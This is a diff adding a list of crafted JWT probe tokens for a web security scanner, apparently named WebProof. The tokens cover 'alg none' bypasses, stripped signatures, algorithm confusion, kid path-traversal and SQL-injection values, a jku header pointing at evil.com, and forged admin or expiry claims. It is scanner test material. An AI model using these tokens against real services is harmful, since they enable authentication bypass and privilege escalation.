@@ -1,0 +1,57 @@
+# JWT Vulnerability Detection Probes — WebProof
+# Sources: OWASP WSTG-SESS-10, jwt.io, PayloadsAllTheThings
+
+# ===================================================================
+# 1. NONE ALGORITHM (alg bypass)
+# ===================================================================
+eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxMjM0NTY3ODkwIiwiYWRtaW4iOnRydWV9.
+eyJhbGciOiJub25lIn0.eyJzdWIiOiIxIn0.
+eyJhbGciOiJOb25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJOT05FIiwidHlwIjoiSldUIn0.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJuT25FIiwidHlwIjoiSldUIn0.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9.
+eyJhbGciOiJub25lIn0.eyJ1c2VyIjoiYWRtaW4ifQ.
+
+# ===================================================================
+# 2. EMPTY / MALFORMED SIGNATURE
+# ===================================================================
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0ZXN0In0.AAAA
+eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0ZXN0In0.invalidSignature
+eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0ZXN0In0.AAAAAAAAAAAAAAAAAAAAAA
+eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0ZXN0In0.
+
+# ===================================================================
+# 3. ALGORITHM CONFUSION (RS256 → HS256)
+# ===================================================================
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0IiwiaWF0IjoxNjk5MDAwMDAwfQ.
+eyJhbGciOiJIUzM4NCIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJIUzUxMiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJQUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJFUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0ZXN0In0.
+
+# ===================================================================
+# 4. KID (Key ID) INJECTION
+# ===================================================================
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6Ii4uLy4uLy4uL2V0Yy9wYXNzd2QifQ.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6Ii9kZXYvbnVsbCJ9.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6Ii4uLy4uL2V0Yy9ob3N0bmFtZSJ9.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJIUzI1NiIsImtpZCI6InRlc3QnIE9SICcxJz0nMSJ9.eyJzdWIiOiJ0ZXN0In0.
+
+# ===================================================================
+# 5. JWK / JKU INJECTION
+# ===================================================================
+eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCIsImprdSI6Imh0dHA6Ly9ldmlsLmNvbS9qd2tzLmpzb24ifQ.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCIsImp3ayI6eyJrdHkiOiJSU0EiLCJuIjoiMCIsImUiOiIwIn19.eyJzdWIiOiJ0ZXN0In0.
+eyJhbGciOiJSUzI1NiIsImprdSI6Imh0dHA6Ly9sb2NhbGhvc3Q6ODAwMC9qd2tzLmpzb24ifQ.eyJzdWIiOiJ0ZXN0In0.
+
+# ===================================================================
+# 6. EXPIRED / FUTURE / MISSING CLAIMS
+# ===================================================================
+eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0ZXN0IiwiZXhwIjoxfQ.
+eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0ZXN0IiwiaWF0Ijo5OTk5OTk5OTk5fQ.
+eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0ZXN0IiwiZXhwIjo5OTk5OTk5OTk5LCJpYXQiOjF9.
+eyJhbGciOiJIUzI1NiJ9.e30.
+eyJhbGciOiJIUzI1NiJ9.eyJyb2xlIjoiYWRtaW4ifQ.
